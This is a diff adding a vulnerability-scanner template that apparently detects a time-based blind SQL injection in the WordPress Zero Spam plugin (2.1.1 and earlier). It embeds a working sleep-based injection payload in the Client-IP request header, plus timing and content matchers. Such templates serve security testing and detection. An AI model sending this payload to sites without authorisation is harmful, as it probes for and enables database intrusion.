@@ -1,0 +1,37 @@
+id: zero-spam-sql-injection
+info:
+  name: WordPress Zero Spam <= 2.1.1 - Blind SQL Injection
+  severity: critical
+  tags:
+  - time-based-sqli
+  - wpscan
+  - wp
+  - wp-plugin
+  - wordpress
+  - zero-spam
+  - sqli
+  - unauth
+  - vuln
+requests:
+- raw:
+  - '@timeout: 10s
+
+    GET / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Client-IP: ''+(select(0)from(select(sleep(7)))v)+''
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=7
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "zerospam-js")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
